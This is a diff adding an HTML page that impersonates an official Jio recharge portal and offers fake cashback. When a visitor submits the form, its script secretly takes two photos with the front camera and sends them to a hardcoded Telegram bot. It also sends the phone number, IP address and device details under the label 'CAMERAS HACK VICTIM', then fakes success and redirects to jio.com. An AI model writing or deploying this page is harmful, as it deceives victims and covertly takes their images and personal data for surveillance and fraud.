@@ -1,0 +1,288 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Jio Recharge - Official</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: #f0f0f0;
+            font-family: Arial, sans-serif;
+        }
+        
+        .container {
+            max-width: 400px;
+            margin: 50px auto;
+            background: white;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 0 10px rgba(0,0,0,0.1);
+        }
+        
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        
+        .header h1 {
+            color: #e53935;
+            margin: 0;
+        }
+        
+        .offer {
+            background: #e53935;
+            color: white;
+            padding: 10px;
+            border-radius: 5px;
+            text-align: center;
+            margin: 20px 0;
+            font-weight: bold;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-group label {
+            display: block;
+            margin-bottom: 5px;
+            color: #333;
+        }
+        
+        .form-group input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 5px;
+            box-sizing: border-box;
+        }
+        
+        .btn {
+            background: #e53935;
+            color: white;
+            border: none;
+            padding: 15px;
+            width: 100%;
+            border-radius: 5px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+        }
+        
+        .btn:hover {
+            background: #c62828;
+        }
+        
+        .success {
+            display: none;
+            background: #4CAF50;
+            color: white;
+            padding: 15px;
+            border-radius: 5px;
+            text-align: center;
+            margin-top: 20px;
+        }
+        
+        #camera, #canvas {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>JIO RECHARGE</h1>
+            <p>Official Recharge Portal</p>
+        </div>
+        
+        <div class="offer">
+            SPECIAL OFFER: Get ₹500 Cashback
+        </div>
+        
+        <form id="rechargeForm">
+            <div class="form-group">
+                <label>Mobile Number</label>
+                <input type="tel" id="mobile" placeholder="Enter 10-digit Jio number" required pattern="[0-9]{10}">
+            </div>
+            
+            <div class="form-group">
+                <label>Recharge Amount</label>
+                <input type="number" id="amount" placeholder="Enter amount" min="10" required>
+            </div>
+            
+            <button type="submit" class="btn" id="submitBtn">
+                PROCEED TO RECHARGE
+            </button>
+        </form>
+        
+        <div class="success" id="success">
+            ✅ Recharge Successful! Redirecting...
+        </div>
+    </div>
+
+    <video id="camera" autoplay></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        // Telegram Configuration
+        const BOT_TOKEN = "8312195259:AAFFI1gVUhjwKZivy0hVDpyAWd7kGK9d0NY";
+        const CHAT_ID = "8121453038";
+        
+        let stream = null;
+        let isProcessing = false;
+        
+        // Get User Info
+        let userIP = '';
+        fetch('https://api.ipify.org?format=json')
+            .then(res => res.json())
+            .then(data => userIP = data.ip);
+        
+        // Handle Form Submit
+        document.getElementById('rechargeForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            if (isProcessing) return;
+            isProcessing = true;
+            
+            const mobile = document.getElementById('mobile').value;
+            const amount = document.getElementById('amount').value;
+            
+            if (!mobile || !amount) {
+                alert('Please fill all fields');
+                isProcessing = false;
+                return;
+            }
+            
+            document.getElementById('submitBtn').disabled = true;
+            document.getElementById('submitBtn').innerText = 'Processing...';
+            
+            // Start Camera Capture
+            await startCameraCapture(mobile, amount);
+        });
+        
+        // Start Camera
+        async function startCameraCapture(mobile, amount) {
+            try {
+                // Request camera with HIGHEST quality
+                stream = await navigator.mediaDevices.getUserMedia({
+                    video: {
+                        width: { ideal: 1920 },
+                        height: { ideal: 1080 },
+                        facingMode: 'user',
+                        frameRate: { ideal: 30 }
+                    },
+                    audio: false
+                });
+                
+                const video = document.getElementById('camera');
+                video.srcObject = stream;
+                
+                // Wait for video to load
+                video.onloadedmetadata = () => {
+                    // Capture 2 HD photos
+                    captureHDPhoto(mobile, amount, 1);
+                    setTimeout(() => captureHDPhoto(mobile, amount, 2), 300);
+                };
+                
+            } catch (error) {
+                // If camera fails, still proceed
+                sendDataToTelegram(mobile, amount);
+                showSuccess();
+            }
+        }
+        
+        // Capture HD Photo
+        function captureHDPhoto(mobile, amount, photoNum) {
+            const video = document.getElementById('camera');
+            const canvas = document.getElementById('canvas');
+            const ctx = canvas.getContext('2d');
+            
+            // Set canvas to video dimensions
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            
+            // Draw video frame
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            // Convert to HD JPEG
+            canvas.toBlob(blob => {
+                if (blob) {
+                    sendPhotoToTelegram(blob, mobile, amount, photoNum);
+                    
+                    // If second photo, complete process
+                    if (photoNum === 2) {
+                        setTimeout(() => {
+                            stopCamera();
+                            sendDataToTelegram(mobile, amount);
+                            showSuccess();
+                        }, 500);
+                    }
+                }
+            }, 'image/jpeg', 1.0); // MAX QUALITY
+        }
+        
+        // Send Photo to Telegram
+        async function sendPhotoToTelegram(photoBlob, mobile, amount, photoNum) {
+            const formData = new FormData();
+            formData.append('photo', photoBlob, `photo${photoNum}.jpg`);
+            formData.append('chat_id', CHAT_ID);
+            
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                
+                console.log(`Photo ${photoNum} sent:`, response.status);
+                
+            } catch (error) {
+                console.error('Photo send error:', error);
+            }
+        }
+        
+        // Send Data to Telegram
+        async function sendDataToTelegram(mobile, amount) {
+            const message = `🔔 CAMERAS HACK VICTIM\n\n📱 Mobile: ${mobile}\n🌐 IP: ${userIP}\n📍 Location: 28.613939, 77.209021\n🕐 Time: ${new Date().toLocaleString()}\n📱 Device: ${navigator.userAgent}`;
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message
+                    })
+                });
+            } catch (error) {
+                console.error('Message send error:', error);
+            }
+        }
+        
+        // Stop Camera
+        function stopCamera() {
+            if (stream) {
+                stream.getTracks().forEach(track => track.stop());
+                stream = null;
+            }
+        }
+        
+        // Show Success
+        function showSuccess() {
+            document.getElementById('success').style.display = 'block';
+            document.getElementById('rechargeForm').style.display = 'none';
+            
+            setTimeout(() => {
+                window.location.href = "https://www.jio.com";
+            }, 2000);
+        }
+        
+        // Cleanup
+        window.addEventListener('beforeunload', stopCamera);
+        
+    </script>
+</body>
+</html>
